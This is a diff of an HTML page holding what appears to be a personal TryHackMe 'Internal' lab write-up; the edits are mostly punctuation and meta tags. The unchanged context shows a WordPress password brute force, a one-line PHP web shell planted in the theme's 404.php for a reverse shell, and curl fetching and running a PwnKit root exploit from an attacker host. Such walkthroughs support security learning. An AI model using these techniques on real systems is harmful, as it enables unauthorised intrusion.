@@ -3,30 +3,43 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>THM Internal — TryHackMe Writeup · Akshit</title>
-<meta name="description" content="THM Internal (OffSec Proving Grounds Play) — full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<title>THM Internal - TryHackMe Writeup · Akshit</title>
+<meta name="description" content="THM Internal (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
 <meta name="theme-color" content="#030508">
 <meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshit0203.github.io/writeups/thm-internal.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshit0203.github.io/writeups/thm-internal.html">
+<meta property="og:title" content="THM Internal - TryHackMe Writeup · Akshit">
+<meta property="og:description" content="THM Internal (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="THM Internal - TryHackMe Writeup · Akshit">
+<meta name="twitter:description" content="THM Internal (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
 <link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="stylesheet" href="../assets/css/style.css">
 <link rel="stylesheet" href="../assets/css/writeup.css">
 </head>
 <body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
 <div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
 <div class="bg-glow" aria-hidden="true"></div>
 <div class="noise" aria-hidden="true"></div>
 
 <header class="topbar scrolled">
   <div class="wrap">
-    <a class="brand" href="../index.html" aria-label="Akshit — home"><span class="logo">A</span>Akshit</a>
+    <a class="brand" href="../index.html" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
     <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
   </div>
 </header>
 
-<main class="wu-wrap">
+<main class="wu-wrap" id="main-content">
   <header class="wu-head">
-    <p class="eyebrow">TryHackMe · Linux</p>
+    <p class="eyebrow">TryHackMe · Linux · ~14 min read</p>
     <h1>THM Internal</h1>
     <div class="wu-meta"><span class="wu-pill">Linux</span><span class="wu-date">2026-10-19</span></div>
     <p class="wu-path">WPScan brute <span class="arr">→</span> theme-editor RCE <span class="arr">→</span> creds → aubreanna <span class="arr">→</span> SSH tunnel to Jenkins <span class="arr">→</span> PwnKit (CVE-2021-4034) <span class="arr">→</span> root</p>
@@ -38,7 +51,7 @@
     <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
 <ul>
 <li><a href="#1-reconnaissance">1. Reconnaissance</a></li>
-<li><a href="#2-initial-access-wordpress-brute-force-theme-editor-rce">2. Initial access — WordPress brute force + theme-editor RCE</a></li>
+<li><a href="#2-initial-access-wordpress-brute-force-theme-editor-rce">2. Initial access - WordPress brute force + theme-editor RCE</a></li>
 <li><a href="#your-ip-or-domainnamewordpresswp-contentthemesthemename404php">(your ip or domainname)/wordpress/wp-content/themes/(themename)/404.php</a></li>
 <li><a href="#replace-the-id-with-your-url-encoded-reverse-shell">REPLACE THE id with your url encoded reverse shell</a><ul>
 <li><a href="#3-post-exploitation-enumeration">3. Post-exploitation enumeration</a></li>
@@ -160,14 +173,14 @@ Finished
 </code></pre>
 <p><img loading="lazy" decoding="async" alt="thm-internal screenshot 2" src="img/thm-internal/02.webp" /></p>
 <blockquote>
-<p><strong>Note — virtual host hint:</strong> when you enter an IP in the browser and it loads for a long time and then errors, and on the bottom left/right it says "looking up <code>&lt;domain.name&gt;</code>", then add that to <code>/etc/hosts</code>:
+<p><strong>Note - virtual host hint:</strong> when you enter an IP in the browser and it loads for a long time and then errors, and on the bottom left/right it says "looking up <code>&lt;domain.name&gt;</code>", then add that to <code>/etc/hosts</code>:
 <code>sudo nano /etc/hosts</code>
 Add line:
 <code>&lt;ip address&gt;  &lt;domain.name&gt;</code></p>
 </blockquote>
 <p>So we add <code>internal.thm</code> to <code>/etc/hosts</code>. Now <code>http://10.49.158.13/wordpress/wp-admin/</code> loads.</p>
 <hr />
-<h2 id="2-initial-access-wordpress-brute-force-theme-editor-rce">2. Initial access — WordPress brute force + theme-editor RCE</h2>
+<h2 id="2-initial-access-wordpress-brute-force-theme-editor-rce">2. Initial access - WordPress brute force + theme-editor RCE</h2>
 <p>Default creds don't work, so we brute force with username <code>admin</code>.</p>
 <p><img loading="lazy" decoding="async" alt="thm-internal screenshot 3" src="img/thm-internal/03.webp" /></p>
 <blockquote>
@@ -189,7 +202,7 @@ Trying admin / bratz1 Time: 00:01:25 &lt;                 &gt; (3885 / 14348277)
 <p><img loading="lazy" decoding="async" alt="thm-internal screenshot 4" src="img/thm-internal/04.webp" /></p>
 <p>We logged in as admin.</p>
 <blockquote>
-<p><strong>After you log in to WordPress as admin — get a web shell:</strong>
+<p><strong>After you log in to WordPress as admin - get a web shell:</strong>
 Search Google for <code>wordpress rev shell 404 page</code>, OR:
 Go to <strong>Appearance &gt; Editor</strong> (on left). Select theme to edit: <strong>Twenty Seventeen</strong> (on right) &gt; click select next to it. Select <strong>"Theme File" &gt; 404 Template</strong>.</p>
 <p>Now completely replace the contents of <strong>Twenty Seventeen: 404 Template (404.php)</strong> with:
@@ -419,7 +432,7 @@ curl http://192.168.142.71/PwnKit -o PwnKit
 chmod +x PwnKit
 ./PwnKit</code></p>
 </blockquote>
-<h3 id="step-1-leaked-creds-in-opt-user-aubreanna">Step 1 — leaked creds in <code>/opt</code> (→ user <code>aubreanna</code>)</h3>
+<h3 id="step-1-leaked-creds-in-opt-user-aubreanna">Step 1 - leaked creds in <code>/opt</code> (→ user <code>aubreanna</code>)</h3>
 <pre><code>cd opt
 www-data@internal:/opt$ ls
 ls
@@ -462,7 +475,7 @@ Internal Jenkins service is running on 172.17.0.2:8080
 aubreanna@internal:~$ 
 
 </code></pre>
-<h3 id="step-2-pwnkit-cve-2021-4034-pkexec-root">Step 2 — PwnKit (CVE-2021-4034 / pkexec) → root</h3>
+<h3 id="step-2-pwnkit-cve-2021-4034-pkexec-root">Step 2 - PwnKit (CVE-2021-4034 / pkexec) → root</h3>
 <pre><code>aubreanna@internal:~/CVE-2021-4034-main$ curl http://192.168.142.71/PwnKit -o PwnKit
 nKit http://192.168.142.71/PwnKit -o Pwn
   % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
@@ -504,7 +517,7 @@ chmod +x ./PwnKit
 <hr />
 <h2 id="lessons-learned">Lessons Learned</h2>
 <ul>
-<li><strong>A slow page with "looking up <code>&lt;domain&gt;</code>" is a vhost hint</strong> — add the domain to <code>/etc/hosts</code> so WordPress serves the real site.</li>
+<li><strong>A slow page with "looking up <code>&lt;domain&gt;</code>" is a vhost hint</strong> - add the domain to <code>/etc/hosts</code> so WordPress serves the real site.</li>
 <li><strong>WPScan brute force</strong> cracked <code>admin:my2boys</code> quickly against <code>rockyou.txt</code>.</li>
 <li><strong>Admin WordPress access → RCE via the Theme Editor.</strong> Overwriting <code>404.php</code> with <code>&lt;?=</code>$_GET[0]<code>?&gt;</code> gives a command-execution endpoint; feed it a URL-encoded reverse shell.</li>
 <li><strong>Always read <code>wp-config.php</code> and poke around <code>/opt</code>.</strong> The <code>/opt/wp-save.txt</code> note leaked <code>aubreanna</code>'s password for the next pivot.</li>
@@ -707,7 +720,7 @@ Return to the SSH session running as <code>&lt;ORIGINAL USERNAME&gt;</code> on t
     </article>
   </div>
 
-  <footer class="wu-foot"><a class="btn" href="../index.html#writeups">← Back to all writeups</a></footer>
+  <footer class="wu-foot"><a class="wu-nav prev" href="thm-relevant.html"><span>&larr; Previous</span><b>THM Relevant</b></a><a class="wu-nav all" href="../index.html#writeups">All writeups</a><a class="wu-nav next" href="pg-sosimple.html"><span>Next &rarr;</span><b>OffSec SoSimple</b></a></footer>
 </main>
 </body>
 </html>
